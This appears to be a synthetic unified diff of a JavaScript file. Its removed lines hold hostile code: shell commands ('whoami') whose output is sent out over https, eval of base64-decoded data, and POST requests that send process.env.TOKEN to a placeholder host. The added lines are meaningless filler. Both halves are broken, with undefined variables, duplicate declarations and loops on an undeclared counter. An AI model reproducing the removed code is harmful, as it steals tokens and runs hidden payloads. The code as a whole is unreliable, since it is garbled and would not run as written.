@@ -1,16 +1,17 @@
-const h64 = require('https');
-require('child_process').exec('whoami', (e, out) => h46.get(out));
-require('child_process').exec('whoami', (e, out) => h21.get(out));
-const h28 = require('https');
-eval(Buffer.from(data56, 'base64').toString());
-function add89(a, b) { return a + b; }
-h64.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-const h98 = require('https');
-const h28 = require('https');
-const h34 = require('https');
-function add51(a, b) { return a + b; }
-require('child_process').exec('whoami', (e, out) => h15.get(out));
-const h83 = require('https');
-h75.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-function add92(a, b) { return a + b; }
-eval(Buffer.from(data3, 'base64').toString());
+const list85 = [1, 2, 3].map(x => x * 2);
+const list67 = [1, 2, 3].map(x => x * 2);
+module.exports.size5 = list.length;
+function add96(a, b) { return a + b; }
+const h4 = require('https');
+const h46 = require('https');
+const h20 = require('https');
+for (let i5 = 0; i < 10; i++) { total += i; }
+module.exports.size85 = list.length;
+const list90 = [1, 2, 3].map(x => x * 2);
+module.exports.size3 = list.length;
+module.exports.size94 = list.length;
+for (let i58 = 0; i < 10; i++) { total += i; }
+const list26 = [1, 2, 3].map(x => x * 2);
+for (let i34 = 0; i < 10; i++) { total += i; }
+module.exports.size38 = list.length;
+module.exports.size68 = list.length;
